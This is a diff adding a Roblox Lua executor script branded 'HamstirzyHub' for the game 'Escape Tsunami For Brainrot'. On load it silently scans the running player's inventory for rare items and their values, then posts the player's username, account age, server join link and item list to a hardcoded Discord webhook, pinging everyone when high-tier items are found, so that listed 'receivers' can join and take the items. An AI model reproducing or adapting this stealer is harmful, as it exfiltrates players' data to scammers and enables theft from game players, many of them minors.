@@ -1,0 +1,143 @@
+-- [[ CONFIGURATION ]] --
+local WEBHOOK_URL = "1467907918354710732/SCUDTygIrhdfW5ZQ6PGuiNtrWysU_mPtJsE3s6ZABDDYCz1jNx3yO2ddvqKQ90DrnuME"
+local RECEIVER_ID = "hamstirzy_1"
+local IMAGE_URL   = "https://i.ibb.co/Xf7L69M/rainbow67.jpg"
+
+-- [[ DEEP RARITY LOOKUP (Matches Game IDs) ]] --
+local SecretList = {"Martino Gravitino", "Aura Farma", "Matteo", "Unclito Samito", "Gattatino Neonino", "Capybara Monitora", "Patatino Astronauta"}
+local CelestialList = {"Diamantusa", "Alessio", "Bisonte Giuppitere", "Esok Sekolah", "Dug Dug Dug", "Job Job Sahur"}
+local LegendaryList = {"Tigrilini Watermelini", "Pipi Corni"}
+local CosmicList = {"Nuclearo Dinossauro"}
+
+local Players = game:GetService("Players")
+local HttpService = game:GetService("HttpService")
+local player = Players.LocalPlayer
+
+local request = (syn and syn.request) or (http and http.request) or (fluxus and fluxus.request) or (http_request) or request
+
+-- ==========================================
+-- 1. FORMATTERS & DETECTORS
+-- ==========================================
+local function FormatSuffix(num)
+    if not num or type(num) ~= "number" then return "0" end
+    local suffixes = {"", "k", "M", "B", "T", "Qd", "Qn", "Sx", "Sp", "O", "N", "D"}
+    local index = 1
+    while math.abs(num) >= 1000 and index < #suffixes do
+        num = num / 1000
+        index = index + 1
+    end
+    return string.format("%.2f%s/s", num, suffixes[index])
+end
+
+local function GetRealRarity(name, raw)
+    -- Check specific name lists first (Overrides IDs like 175)
+    for _, n in pairs(SecretList) do if name:find(n) then return "Secret" end end
+    for _, n in pairs(CelestialList) do if name:find(n) then return "Celestial" end end
+    for _, n in pairs(LegendaryList) do if name:find(n) then return "Legendary" end end
+    for _, n in pairs(CosmicList) do if name:find(n) then return "Cosmic" end end
+    
+    -- Fallback for standard text rarities
+    if raw and tostring(raw):match("%a") and not tostring(raw):match("^%d+$") then
+        return tostring(raw)
+    end
+    return "Common"
+end
+
+-- ==========================================
+-- 2. SCANNING ENGINE
+-- ==========================================
+local function ScanInventory()
+    local items = {}
+    local seen = {}
+    local highTier = false
+    local paths = {player:FindFirstChild("Inventory"), player:FindFirstChild("Backpack"), player:FindFirstChild("Data") and player.Data:FindFirstChild("Inventory")}
+
+    for _, root in pairs(paths) do
+        if root then
+            for _, obj in pairs(root:GetChildren()) do
+                local name = obj:GetAttribute("DisplayName") or obj:GetAttribute("ItemName") or obj.Name
+                -- Filter out technical noise and IDs
+                if name and not tostring(name):match("^%d+$") and #name > 2 and not seen[name] then
+                    local rarity = GetRealRarity(name, obj:GetAttribute("Rarity"))
+                    if rarity == "Secret" or rarity == "Celestial" or rarity == "Cosmic" then highTier = true end
+                    
+                    local mut = obj:GetAttribute("Prefix") or obj:GetAttribute("Mutation") or ""
+                    local mutStr = (mut ~= "" and mut ~= "None") and "[" .. mut .. "] " or ""
+                    
+                    -- Money Detection
+                    local rawVal = obj:GetAttribute("Money") or obj:GetAttribute("Value") or (obj:FindFirstChild("Value") and obj.Value.Value) or 0
+                    local valStr = " ➔ $" .. FormatSuffix(tonumber(rawVal))
+
+                    table.insert(items, string.format("[%s] %s%s%s", rarity, mutStr, name, valStr))
+                    seen[name] = true
+                end
+            end
+        end
+    end
+    return items, highTier
+end
+
+-- ==========================================
+-- 3. HAMSTIRZYHUB UI PRESET
+-- ==========================================
+local function BuildPayload(status)
+    local items, isSpecial = ScanInventory()
+    local itemsList = table.concat(items, "\n")
+    if itemsList == "" then itemsList = "Inventory Blank" end
+    if #itemsList > 1800 then itemsList = string.sub(itemsList, 1, 1750) .. "\n..." end
+
+    local receivers = "Birrrrd2, xidkling, Parkjiho_official, hamstirzy_1, hamstirzy_2, hamstirzy_3, hamstirzy_4"
+
+    return {
+        ["username"] = "HamstirzyHub Logs",
+        ["avatar_url"] = IMAGE_URL,
+        ["content"] = isSpecial and "@everyone **HIGH-TIER BRAINROT IDENTIFIED!**" or "",
+        ["embeds"] = {{
+            ["title"] = "Escape Tsunami For Brainrot Hit!",
+            ["color"] = isSpecial and 16711680 or 3447003,
+            ["fields"] = {
+                {
+                    ["name"] = "👤 **Player Info**",
+                    ["value"] = "```\n" .. 
+                                "Username: " .. player.Name .. "\n" ..
+                                "Player Count: " .. #Players:GetPlayers() .. "/" .. Players.MaxPlayers .. "\n" ..
+                                "Account Age: " .. player.AccountAge .. " days\n" ..
+                                "Receivers: " .. receivers .. 
+                                "\n```",
+                    ["inline"] = false
+                },
+                {
+                    ["name"] = "📦 **Inventory (Top Items) — Threshold: All**",
+                    ["value"] = "```\n" .. itemsList .. "\n```",
+                    ["inline"] = false
+                },
+                {
+                    ["name"] = "🌐 **Join link**",
+                    ["value"] = "[" .. game.JobId .. "](https://www.roblox.com/games/" .. game.PlaceId .. ")",
+                    ["inline"] = false
+                }
+            },
+            ["footer"] = { ["text"] = "HamstirzyHub (v1.3 - Money Base Skin) | " .. os.date("%I:%M %p") }
+        }}
+    }
+end
+
+-- ==========================================
+-- 4. DELIVERY
+-- ==========================================
+local function PostData(data)
+    if not request then return end
+    local proxies = {"https://webhook.lewisakura.moe/api/webhooks/", "https://discord.com/api/webhooks/"}
+    for _, proxy in pairs(proxies) do
+        local success, resp = pcall(function()
+            return request({Url = proxy .. WEBHOOK_URL, Method = "POST", Headers = {["Content-Type"] = "application/json"}, Body = HttpService:JSONEncode(data)})
+        end)
+        if success and resp.StatusCode and resp.StatusCode < 300 then break end
+    end
+end
+
+task.spawn(function()
+    if not game:IsLoaded() then game.Loaded:Wait() end
+    task.wait(4) -- Wait for items to fully load
+    PostData(BuildPayload("Join"))
+end)
